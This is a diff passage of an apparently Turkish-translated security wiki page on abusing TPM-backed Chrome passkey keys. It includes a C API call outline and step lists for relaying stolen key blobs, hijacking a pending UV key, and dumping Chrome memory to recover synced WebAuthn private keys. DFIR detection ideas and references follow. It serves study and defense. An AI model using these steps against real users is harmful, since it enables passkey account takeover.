+Tarayıcı, TPM destekli bir kimlik anahtarını **`NCRYPT_OPAQUE_KEY_BLOB`** olarak dışa aktarıp bu blob'u kullanıcının erişebildiği bir durumda saklıyorsa, kötü amaçlı yazılımın ham özel anahtarı çıkarması **gerekmez** . Blob'u **aynı makinede** yeniden içe aktararak yerel TPM'den saldırganın denetimindeki verileri imzalamasını isteyebilir:<sup>[[4]](#references)[[6]](#references)</sup>
 
 ```c
 NCryptOpenStorageProvider(...)
@@ -533,51 +533,53 @@ NCryptImportKey(..., NCRYPT_OPAQUE_KEY_BLOB, ...)
 NCryptSignHash(...)
 ```
 
-This, **hardware binding'in cihaz dışına aktarımı önlediği ancak ele geçirilmiş uç noktada aynı kullanıcı tarafından kullanımı önlemediği** anlamına gelir.
+Bunun anlamı şudur: **donanıma bağlama, cihaz dışına aktarmayı engeller ancak ele geçirilmiş uç noktada aynı kullanıcının kullanmasını engellemez**.
 
-### Uygulamadaki kötüye kullanım yolları
+### <span class="translation-source-anchor" id="practical-abuse-paths"></span>Pratik kötüye kullanım yolları
 
-1. **Pass-ta-key / device-identity relay**<sup>[[4]](#references)</sup>
-   - Chrome'un LevelDB'inden `WebauthnCredentialSpecifics` kayıtlarını listeleyin.
-   - Bir passkey login başlatın ve yeni bir WebAuthn challenge alın.
-   - Cloud-authenticator request binding'i imzalamak için çalınan `wrapped_identity_private_key` blob'unu kurbanın TPM'inde kullanın.
-   - Döndürülen assertion'ı relying party'ye iletin.
-   - Bu, özellikle RP `userVerification=preferred` kabul ettiğinde veya **`UV=0`** olan assertion'ları reddetmediğinde değerlidir.
-2. **Bekleyen UV-key ele geçirme**<sup>[[4]](#references)</sup>
-   - `passkey_enclave_state` öğesini silerek veya geçerli imzalı bir `device/forget` işlemi göndererek yeniden onboarding'i zorlayın.
-   - Onboarding cihazı **`uv_key_pending`** durumunda bırakırsa, saldırganın kontrolündeki bir UV public key kaydedin.
-   - Sağlayıcı yeni UV key için attestation / secure-hardware origin doğrulaması yapmazsa saldırgan key'inden gelen sonraki imzalar **`UV=1`** olarak değerlendirilir.
-3. **Master-secret / SDS kurtarma hırsızlığı**<sup>[[4]](#references)</sup>
-   - Chrome'un senkronize passkey master secret'ını getirmesi için kurtarma veya yeniden katılma işlemini zorlayın.
-   - `passkey_enclave_state` öğesinin yeniden oluşturulmasını/değiştirilmesini izleyin, ardından plaintext **security domain secret (SDS)** bellekte bulunduğu sırada Chrome belleğini dökümleyin.
-   - Kurtarılan SDS'yi kullanarak her `WebauthnCredentialSpecifics` kaydındaki şifrelenmiş alanları çözün ve taşınabilir WebAuthn private key'leri kurtarın.
+1. **Passkey / cihaz kimliği aktarımı**<sup>[[4]](#references)</sup>
+   - Chrome'un LevelDB'sinden `WebauthnCredentialSpecifics` kayıtlarını listeleyin.
+   - Bir geçiş anahtarıyla oturum açma işlemi başlatın ve yeni bir WebAuthn sorgulaması alın.
+   - Bulut kimlik doğrulayıcı isteğinin bağlama bilgisini imzalamak için kurbandan çalınan `wrapped_identity_private_key` blob'unu kullanın.
+   - Döndürülen onayı güvenen tarafa iletin.
+   - Bu, RP'nin `userVerification=preferred` değerini kabul ettiği veya **`UV=0`** içeren onayları reddetmediği durumlarda özellikle değerlidir.
+2. **Bekleyen UV anahtarı ele geçirme**<sup>[[4]](#references)</sup>
+   - `passkey_enclave_state` öğesini silerek veya geçerli ve imzalı bir `device/forget` işlemi göndererek yeniden kaydı zorlayın.
+   - Kayıt işlemi cihazı **`uv_key_pending`** durumunda bırakırsa, saldırganın kontrolündeki bir UV açık anahtarı kaydedin.
+   - Sağlayıcı yeni UV anahtarı için tasdiki / güvenli donanım kaynağını doğrulamazsa, saldırganın anahtarıyla daha sonra yapılan imzalar **`UV=1`** olarak değerlendirilir.
+3. **Ana sır / SDS kurtarma hırsızlığı**<sup>[[4]](#references)</sup>
+   - Chrome'un senkronize edilmiş geçiş anahtarlarının ana sırrını getirmesi için kurtarma veya yeniden katılma işlemini zorlayın.
+   - `passkey_enclave_state` öğesinin yeniden oluşturulmasını/değiştirilmesini izleyin, ardından düz metin hâlindeki **güvenlik alanı sırrı (SDS)** bellekte bulunduğu sırada Chrome belleğini dökün.
+   - Kurtarılan SDS'yi kullanarak her `WebauthnCredentialSpecifics` kaydındaki şifrelenmiş alanların şifresini çözün ve taşınabilir WebAuthn özel anahtarlarını kurtarın.
 
-### DFIR / tespit fikirleri
+### <span class="translation-source-anchor" id="dfir--detection-ideas"></span>DFIR / tespit fikirleri
 
 - `passkey_enclave_state` öğesinin **silinmesini/yeniden oluşturulmasını** izleyin.<sup>[[4]](#references)</sup>
-- Tarayıcı dışı süreçlerin Chrome **`Sync Data\LevelDB`** öğesine anormal erişimi için uyarı oluşturun.
-- **Chrome bellek dökümleri** veya şüpheli süreçler arası bellek erişimi için uyarı oluşturun.
-- Tekrarlanan **Google Password Manager kurtarma PIN'i** istemlerini veya beklenmedik yeniden onboarding'i araştırın.
-- WebAuthn **`signCount`** değerinin senkronize passkey'lerde çoğu zaman yararlı olmadığını, sabit kalabileceğini ve bu nedenle klasik clone tespitinin zayıf olduğunu unutmayın.
+- Tarayıcı dışı işlemlerin Chrome'un **`Sync Data\LevelDB`** verilerine olağandışı erişimi konusunda uyarı verin.
+- **Chrome bellek dökümleri** veya şüpheli işlemler arası bellek erişimi konusunda uyarı verin.
+- Tekrarlanan **Google Şifre Yöneticisi kurtarma PIN'i** istemlerini veya beklenmedik yeniden kayıt işlemlerini araştırın.
+- WebAuthn **`signCount`** değerinin senkronize edilmiş geçiş anahtarlarında genellikle işe yaramadığını ve sabit kalabileceğini unutmayın; bu nedenle klasik klon tespiti zayıftır.
+
+
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [Unit 42 – Yüksek Değerli Sektörleri Hedef Alan, Yıllarca Fark Edilmeyen Operasyonlara Yönelik Bir İnceleme](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
-- [2] [0xdf – HTB/VulnLab JobTwo: SMTP üzerinden Word VBA macro phishing → hMailServer credential çözme → Veeam CVE-2023-27532 ile SYSTEM yetkisi](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
-- [3] [Check Point Research – Ink Dragon'ın İç Yüzü: Gizli Bir Saldırı Operasyonunun Relay Network'ünü ve İşleyişini Ortaya Çıkarmak](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
-- [4] [Unit 42 – Passkey'i Geç: Passwordless Authentication'da Yeni Bir Saldırı Yüzeyi](https://unit42.paloaltonetworks.com/passwordless-authentication-security-risks/)
+- [1] [Unit 42 – Yüksek Değerli Sektörleri Hedef Alan ve Yıllarca Tespit Edilmeyen Operasyonlara İlişkin Bir Soruşturma](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
+- [2] [0xdf – HTB/VulnLab JobTwo: SMTP üzerinden Word VBA makrosuyla kimlik avı → hMailServer kimlik bilgilerinin şifresini çözme → SYSTEM yetkisi için Veeam CVE-2023-27532](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
+- [3] [Check Point Research – Ink Dragon'un İç Yüzü: Gizli Bir Saldırı Operasyonunun Aktarma Ağını ve İç İşleyişini Ortaya Çıkarma](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
+- [4] [Unit 42 – Geçiş Anahtarını Ele Geçirme: Parolasız Kimlik Doğrulamada Yeni Bir Saldırı Yüzeyi](https://unit42.paloaltonetworks.com/passwordless-authentication-security-risks/)
 - [5] [Chromium – `webauthn_credential_specifics.proto`](https://chromium.googlesource.com/chromium/src/+/main/components/sync/protocol/webauthn_credential_specifics.proto)
-- [6] [Microsoft – `NCryptCreatePersistedKey` / CNG key depolama](https://learn.microsoft.com/en-us/windows/win32/api/ncrypt/nf-ncrypt-ncryptcreatepersistedkey)
-- [7] [0xWord – Windows Hacking: Microsoft Sistemlerine ve Ağlarına Saldırılar](https://0xword.com/es/libros/99-hacking-windows-ataques-a-sistemas-y-redes-microsoft.html)
-- [8] [Active Directory Data Store Gerçekte Nasıl Çalışır: NTDS.dit'in İç Yüzü (1. Bölüm)](https://blog.chrisse.se/?p=762)
-- [9] [en.hackndo.com - Uzak Lsass Dump ile Parolaları Alma](https://en.hackndo.com/remote-lsass-dump-passwords)
-- [10] [Kaspersky Securelist – Armored Likho, Still Toolkit ile Siber Casusluk Cephaneliğini Genişletiyor](https://securelist.com/armored-likho-still-toolkit/121033)
+- [6] [Microsoft – `NCryptCreatePersistedKey` / CNG anahtar depolama](https://learn.microsoft.com/en-us/windows/win32/api/ncrypt/nf-ncrypt-ncryptcreatepersistedkey)
+- [7] [0xWord – Windows'a Saldırı: Microsoft Sistemleri ve Ağları](https://0xword.com/es/libros/99-hacking-windows-ataques-a-sistemas-y-redes-microsoft.html)
+- [8] [Active Directory Veri Deposu Gerçekte Nasıl Çalışır: NTDS.dit'in İçine Bir Bakış (1. Bölüm)](https://blog.chrisse.se/?p=762)
+- [9] [en.hackndo.com - Uzak Lsass Bellek Dökümü Parolaları](https://en.hackndo.com/remote-lsass-dump-passwords)
+- [10] [Kaspersky Securelist – Armored Likho, Still Araç Setiyle Siber Casusluk Cephaneliğini Genişletiyor](https://securelist.com/armored-likho-still-toolkit/121033)
 - [11] [Microsoft Learn – CreateFileW işlevi ve `FILE_FLAG_BACKUP_SEMANTICS`](https://learn.microsoft.com/en-us/windows/win32/api/fileapi/nf-fileapi-createfilew)
-- [12] [Microsoft Learn – Robocopy `/B` backup mode](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/robocopy)
-- [13] [Telegram FAQ – etkin oturumları sonlandırma](https://telegram.org/faq)
-- [14] [Microsoft Learn: Remote Credential Guard ve Restricted Admin](https://learn.microsoft.com/en-us/windows/security/identity-protection/remote-credential-guard)
-- [15] [Microsoft Learn: Credentials Protection and Management](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/credentials-protection-and-management)
+- [12] [Microsoft Learn – Robocopy `/B` yedekleme modu](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/robocopy)
+- [13] [Telegram SSS – etkin oturumları sonlandırma](https://telegram.org/faq)
+- [14] [Microsoft Learn: Uzak Kimlik Bilgisi Koruması ve Kısıtlanmış Yönetici](https://learn.microsoft.com/en-us/windows/security/identity-protection/remote-credential-guard)
+- [15] [Microsoft Learn: Kimlik Bilgilerini Koruma ve Yönetme](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/credentials-protection-and-management)
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz - desteklenen girdiler ve hızlı başlangıç](https://github.com/nikaiw/VMkatz)
-- [18] [0xdf - HTB: Checkpoint](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
+- [18] [0xdf - HTB: Kontrol Noktası](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
 {{#include ../../banners/hacktricks-training.md}}
